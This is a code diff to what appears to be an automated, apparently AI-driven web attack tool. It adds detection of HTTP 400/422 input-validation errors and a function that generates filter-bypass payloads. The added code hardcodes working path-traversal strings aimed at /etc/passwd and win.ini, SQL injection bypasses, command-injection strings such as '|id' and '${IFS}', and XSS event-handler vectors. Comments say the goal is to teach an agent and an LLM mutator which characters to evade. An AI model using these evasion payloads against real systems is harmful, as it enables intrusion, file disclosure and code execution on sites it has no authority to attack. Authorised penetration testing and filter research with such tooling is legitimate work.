@@ -24,7 +24,7 @@ from __future__ import annotations
 
 import re
 from dataclasses import dataclass
-from typing import Optional
+from typing import List, Optional, Tuple
 
 # Status codes that, on their own, indicate the request was refused by an edge
 # control rather than handled by the application. 999 is used by some WAFs.
@@ -136,3 +136,175 @@ def detect_block(
         )
 
     return BlockVerdict(is_block=False)
+
+
+# ── Endpoint-local HTTP 400 / 422 validation filter detection ─────────────
+# Distinct from ``detect_block`` on purpose: a 400/422 character or pattern
+# validation error ("character '/' is not allowed") is an endpoint-local input
+# filter, NOT a host-wide edge WAF, so it must never trigger host-wide WAF
+# suppression in SessionIntelligence while still teaching the active agent (and
+# LLM mutator) which characters/tokens to evade.
+
+_VALIDATION_FILTER_STATUS = frozenset({400, 422})
+
+_VALIDATION_FILTER_RE = re.compile(
+    r"validation\s+failed|"
+    r"(?:character|char|token|sequence|pattern|substring)s?\s*"
+    r"(?:['\"`][^'\"`]{1,24}['\"`]\s*)?"
+    r"(?:is\s+|are\s+)?(?:not\s+allowed|forbidden|prohibited|disallowed|invalid|illegal|blocked|rejected)|"
+    r"(?:invalid|illegal|forbidden|disallowed|prohibited|unsafe)\s+"
+    r"(?:character|char|characters|pattern|sequence|path|syntax|token)s?|"
+    r"(?:slash|backslash|quote|apostrophe|whitespace|space|semicolon|pipe|angle\s+bracket|traversal|dot-dot)s?\s+"
+    r"(?:is\s+|are\s+)?(?:not\s+allowed|forbidden|prohibited|disallowed|rejected)|"
+    r"must\s+not\s+contain|"
+    r"contains?\s+(?:invalid|illegal|forbidden|disallowed|prohibited)\s+"
+    r"(?:character|char|characters|pattern|sequence|token)s?",
+    re.IGNORECASE,
+)
+
+# Captures explicit quoted tokens cited by a validation error message, e.g.:
+#   "character '/' is not allowed" -> "/"
+#   "illegal character '..' in path" -> ".."
+#   "must not contain '<script>'" -> "<script>"
+_QUOTED_FILTER_TOKEN_RE = re.compile(
+    r"(?:character|char|token|sequence|pattern|substring|contain|disallow\w*|forbid\w*|illegal|invalid)"
+    r"[^'\"`\n]{0,25}['\"`]([^'\"`\r\n]{1,16})['\"`]"
+    r"|['\"`]([^'\"`\r\n]{1,16})['\"`]\s*(?:is\s+|are\s+)?(?:not\s+allowed|forbidden|prohibited|disallowed|illegal)",
+    re.IGNORECASE,
+)
+
+_NAMED_TOKEN_HINTS: Tuple[Tuple[re.Pattern, str], ...] = (
+    (re.compile(r"\bforward\s+slash\b|\bslashes?\b", re.IGNORECASE), "/"),
+    (re.compile(r"\bbackslash(?:es)?\b", re.IGNORECASE), "\\"),
+    (re.compile(r"\b(?:single\s+quote|apostrophe)s?\b", re.IGNORECASE), "'"),
+    (re.compile(r"\bquotes?\b", re.IGNORECASE), "'"),
+    (re.compile(r"\b(?:space|whitespace)s?\b", re.IGNORECASE), " "),
+    (re.compile(r"\bsemicolons?\b", re.IGNORECASE), ";"),
+    (re.compile(r"\b(?:traversal|dot-dot)\b", re.IGNORECASE), ".."),
+)
+
+
+@dataclass(frozen=True)
+class ValidationFilterVerdict:
+    """Result of an HTTP 400/422 input-validation filter check."""
+    is_filter: bool
+    blocked_tokens: Tuple[str, ...] = ()
+    signal: str = ""
+
+
+def detect_validation_filter(
+    status_code: int,
+    body: str,
+    baseline_status: Optional[int] = None,
+) -> ValidationFilterVerdict:
+    """Detect whether an HTTP 400/422 response reveals an input character/pattern filter.
+
+    Ignores endpoints whose unmodified baseline already returned 400/422 and
+    generic schema/allowlist 400s (e.g. ``"Unknown template name"``, ``"Missing field"``)
+    that do not expose a bypassable character/pattern rule.
+    """
+    if status_code not in _VALIDATION_FILTER_STATUS:
+        return ValidationFilterVerdict(is_filter=False)
+    if baseline_status is not None and baseline_status in _VALIDATION_FILTER_STATUS:
+        return ValidationFilterVerdict(is_filter=False)
+
+    body_prefix = (body or "")[:2000]
+    match = _VALIDATION_FILTER_RE.search(body_prefix)
+    if match is None:
+        return ValidationFilterVerdict(is_filter=False)
+
+    tokens: List[str] = []
+    for qm in _QUOTED_FILTER_TOKEN_RE.finditer(body_prefix):
+        tok = qm.group(1) or qm.group(2) or ""
+        # Ignore field/parameter identifiers (pure alphanumeric words like 'file' or 'email')
+        # unless they are SQL/XSS keywords with punctuation.
+        if tok and not tok.isalnum() and tok not in tokens:
+            tokens.append(tok)
+
+    for hint_re, implied_tok in _NAMED_TOKEN_HINTS:
+        if hint_re.search(body_prefix) and implied_tok not in tokens:
+            tokens.append(implied_tok)
+
+    snippet = body_prefix.strip().replace("\n", " ")[:140]
+    return ValidationFilterVerdict(
+        is_filter=True,
+        blocked_tokens=tuple(tokens),
+        signal=f"HTTP {status_code} validation filter: {snippet}",
+    )
+
+
+def synthesize_validation_evasions(
+    attack_type: str,
+    payload: str,
+    verdict: ValidationFilterVerdict,
+    encoding_hint: str = "",
+) -> List[str]:
+    """Deterministically synthesize up to 4 targeted evasion payloads for an observed
+    HTTP 400/422 validation filter (or wire ``encoding_hint``), with zero LLM calls."""
+    if not verdict.is_filter and not encoding_hint:
+        return []
+
+    blocked = set(verdict.blocked_tokens)
+    sig_lower = (verdict.signal or "").lower()
+    candidates: List[str] = []
+
+    if attack_type == "lfi":
+        slash_blocked = (
+            "/" in blocked
+            or "slash" in sig_lower
+            or encoding_hint == "backslash-path"
+            or (verdict.is_filter and "/" in payload)
+        )
+        if slash_blocked:
+            if "/" in payload:
+                candidates.append(payload.replace("/", "\\"))
+            candidates.extend([
+                "..\\..\\..\\..\\etc\\passwd",
+                "..\\..\\..\\..\\windows\\win.ini",
+                "..%5c..%5c..%5c..%5cetc%5cpasswd",
+                "..%252f..%252f..%252f..%252fetc%252fpasswd",
+            ])
+        if ".." in blocked or "traversal" in sig_lower or "dot" in sig_lower:
+            candidates.extend([
+                "....\\\\....\\\\....\\\\etc\\\\passwd",
+                "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+            ])
+        if encoding_hint == "double-url-encoded":
+            candidates.extend([
+                "%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+                "..%255c..%255c..%255c..%255cetc%255cpasswd",
+            ])
+
+    elif attack_type == "sqli":
+        if " " in blocked or "space" in sig_lower:
+            if " " in payload:
+                candidates.append(payload.replace(" ", "/**/"))
+            candidates.append("1'/**/OR/**/1=1--/**/-")
+        if "'" in blocked or '"' in blocked or "quote" in sig_lower:
+            candidates.extend([
+                "1 OR 1=1-- -",
+                "%2527/**/OR/**/1=1--/**/-",
+            ])
+
+    elif attack_type == "cmdi":
+        if ";" in blocked or "semicolon" in sig_lower:
+            candidates.extend(["|id", "%0aid"])
+        if " " in blocked or "space" in sig_lower:
+            if " " in payload:
+                candidates.append(payload.replace(" ", "${IFS}"))
+            candidates.append(";id")
+
+    elif attack_type == "xss":
+        if " " in blocked or any("<script" in t.lower() for t in blocked):
+            candidates.extend([
+                "<svg/onload=alert(1)>",
+                "<img/src=x/onerror=alert(1)>",
+            ])
+
+    out: List[str] = []
+    for cand in candidates:
+        if cand and cand != payload and cand not in out:
+            out.append(cand)
+        if len(out) >= 4:
+            break
+    return out
